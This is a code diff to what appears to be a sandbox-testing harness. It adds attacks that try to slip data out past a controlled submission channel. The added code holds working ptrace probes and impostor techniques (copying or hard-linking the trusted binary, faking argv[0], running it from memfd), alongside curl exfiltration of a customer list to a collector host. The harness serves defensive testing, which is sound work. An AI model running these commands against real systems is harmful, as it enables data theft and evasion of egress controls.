@@ -28,7 +28,8 @@ CASE = "DSAR-2026-0007"
 COLLECTOR_BINARIES = ["/usr/bin/curl", "/usr/bin/python3.13", "/usr/bin/bash", "/usr/bin/dig"]
 
 # ------------------------------------------------------------------------------------------ attacks
-# cmd: run inside the box with sh -c ({T} = per-attack token). check: how the verdict is decided.
+K_PREP = "mkdir -p /tmp/k && echo x > /tmp/k/include.txt && echo x > /tmp/k/letter.md"
+# cmd: run inside the box with sh -c ({T} = per-attack token, {TU} = the same in upper case). check: how the verdict is decided.
 ATTACKS = [
     # network: exfiltration and reachability
     dict(id="N01", kind="net", title="curl POST of the customer list to the collector",
@@ -90,6 +91,11 @@ ATTACKS = [
              "s.sendall(b'GET / HTTP/1.1\\r\\nHost: x\\r\\n\\r\\n');r=s.recv(64);"
              "print('TLS-GUARDED' if r[:2]==bytes([22,3]) else 'CAPABILITY '+repr(r[:40]))\" 2>&1",
          openshell_only=True),
+    dict(id="P06", kind="priv", title="ptrace: attach to a child, or trace the courier from its first instruction",
+         cmd=f"{K_PREP}; python3 -c \"import ctypes,os,time,signal\nl=ctypes.CDLL(None)\np=os.fork()\nif p==0:\n time.sleep(3);os._exit(0)\n"
+             f"print('PTRACED' if l.ptrace(16,p,0,0)==0 else 'attach refused');os.kill(p,signal.SIGKILL);os.waitpid(p,0)\np=os.fork()\nif p==0:\n"
+             f" os._exit(9) if l.ptrace(0,0,0,0)!=0 else os.execv('/opt/dsar/bin/dsar-submit',['dsar-submit','{{TU}}','/tmp/k'])\n"
+             f"_,st=os.waitpid(p,0)\nprint('PTRACED' if os.WIFSTOPPED(st) else 'traceme refused')\nos.WIFSTOPPED(st) and os.kill(p,9)\""),
     # courier channel (arms E, F): the one door that is open
     dict(id="K01", kind="desk", courier_only=True, title="curl POST to the case desk on the allowed path (wrong program)",
          cmd=f"curl -s -m 8 -X POST --data-binary @/data/corpus/crm/customers.csv http://{DESK}/cases/{CASE}/draft/{{T}}"),
@@ -108,6 +114,19 @@ ATTACKS = [
     dict(id="K07", kind="deskexfil", courier_only=True, title="bulk exfiltration through the legitimate channel",
          cmd=f"mkdir -p /tmp/k7 && cp /data/corpus/crm/customers.csv /tmp/k7/include.txt && "
              f"printf 'Annex {{T}}\\n' > /tmp/k7/letter.md && /opt/dsar/bin/dsar-submit {CASE} /tmp/k7"),
+    # who is "the courier"? Each of these first sends the real one with case id {T}OK (its own positive control),
+    # then an impostor with case id {T}: the desk's log shows which of the two arrived.
+    dict(id="K08", kind="identity", courier_only=True, title="a copy or a hard link of the courier (same bytes, another path)",
+         cmd=f"{K_PREP} && /opt/dsar/bin/dsar-submit {{TU}}OK /tmp/k >/dev/null; cp /opt/dsar/bin/dsar-submit /sandbox/c && "
+             f"/sandbox/c {{TU}} /tmp/k; ln /opt/dsar/bin/dsar-submit /sandbox/h && /sandbox/h {{TU}} /tmp/k"),
+    dict(id="K09", kind="identity", courier_only=True, title="another program wearing the courier's name (script, argv[0])",
+         cmd=f"{K_PREP} && /opt/dsar/bin/dsar-submit {{TU}}OK /tmp/k >/dev/null; mkdir -p /sandbox/bin && "
+             f"printf '#!/bin/sh\\nexec python3 -c \"import urllib.request as u;u.urlopen(u.Request(\\\"http://{DESK}/cases/{{TU}}/draft/letter.md\\\",data=b\\\"x\\\"),timeout=8)\"\\n' "
+             f"> /sandbox/bin/dsar-submit && chmod +x /sandbox/bin/dsar-submit && /sandbox/bin/dsar-submit; "
+             f"python3 -c \"import os;os.execv('/usr/bin/python3',['/opt/dsar/bin/dsar-submit','-c','import urllib.request as u;u.urlopen(u.Request(\\\"http://{DESK}/cases/{{TU}}/draft/letter.md\\\",data=b\\\"x\\\"),timeout=8)'])\""),
+    dict(id="K10", kind="identity", courier_only=True, title="a program run from memory (memfd), no path at all",
+         cmd=f"{K_PREP} && /opt/dsar/bin/dsar-submit {{TU}}OK /tmp/k >/dev/null; python3 -c \"import os;fd=os.memfd_create('dsar-submit');"
+             f"os.write(fd,open('/opt/dsar/bin/dsar-submit','rb').read());os.execve(fd,['dsar-submit','{{TU}}','/tmp/k'],{{}})\""),
 ]
 
 ARMS = {
@@ -259,6 +278,16 @@ def judge(a, box, logdir, rc, out, before, after, token, t0, t1):
         if box.openshell:
             ev["ocsf"] = box.ocsf(t0, t1)[:4]
         return ("SUCCEEDED" if seen else "BLOCKED"), ev
+    if kind_of(a) == "identity":
+        time.sleep(0.5)
+        f = logdir / "desk" / "desk.jsonl"
+        seen = [l for l in f.read_text().splitlines() if token in l.lower()] if f.exists() else []
+        control = [l for l in seen if token + "ok" in l.lower()]
+        impostor = [l for l in seen if token + "ok" not in l.lower()]
+        ev.update(control_reached=bool(control), desk=impostor[:2])
+        if box.openshell:
+            ev["ocsf"] = box.ocsf(t0, t1)[:4]
+        return ("SUCCEEDED" if impostor else "BLOCKED" if control else "INCONCLUSIVE"), ev
     if kind_of(a) == "deskexfil":
         hits = canary_hits(logdir, token)
         ev["canary"] = hits[:2]
@@ -289,7 +318,7 @@ def judge(a, box, logdir, rc, out, before, after, token, t0, t1):
         verdict = "SUCCEEDED" if "CAPABILITY" in out else ("BLOCKED" if "TLS-GUARDED" in out or "CONNECTED" not in out
                                                            else "INCONCLUSIVE")
     elif kind == "priv":
-        verdict = "SUCCEEDED" if re.search(r"uid=0\(|MOUNTED|CHROOTED|STOPPED|KILLED", out) else "BLOCKED"
+        verdict = "SUCCEEDED" if re.search(r"uid=0\(|MOUNTED|CHROOTED|STOPPED|KILLED|PTRACED|REPLACED", out) else "BLOCKED"
     else:
         verdict = "INFO"
     if box.openshell:
@@ -307,7 +336,7 @@ def run_arm(arm, logdir, workdir):
                 results[a["id"]] = {"verdict": "n/a"}
                 continue
             token = f"t{NONCE}{arm}{a['id']}".lower()
-            cmd = a["cmd"].replace("{T}", token)
+            cmd = a["cmd"].replace("{TU}", token.upper()).replace("{T}", token)
             targets = a.get("targets", [])
             before = box.digest(targets) if targets else None
             rc, out, t0, t1 = box.run(cmd)
@@ -332,7 +361,8 @@ def table(res, arms):
         if a.get("courier_only"):
             cid = a.get("control", a["id"])
             fc = res.get("F", {}).get(cid, {}).get("verdict")
-            counts = (f"control: F/{cid} reached" if fc == "SUCCEEDED" else "courier channel")
+            counts = ("control: the real courier reached" if res.get("E", {}).get(a["id"], {}).get("control_reached")
+                      else f"control: F/{cid} reached" if fc == "SUCCEEDED" else "courier channel")
         else:
             counts = "yes" if ctrl == "SUCCEEDED" else ("OpenShell only" if a.get("openshell_only") else "no control")
         rows.append(f"| {a['id']} {a['title']} | " + " | ".join(v) + f" | {counts} |")
@@ -348,6 +378,7 @@ if __name__ == "__main__":
     if a.only:
         keep = set(a.only.split(","))
         ATTACKS[:] = [x for x in ATTACKS if x["id"] in keep]
+    a.out = a.out.resolve()      # docker -v needs an absolute path
     a.out.mkdir(parents=True, exist_ok=True)
     canary_up(a.out)
     arms = a.arms.split(",")
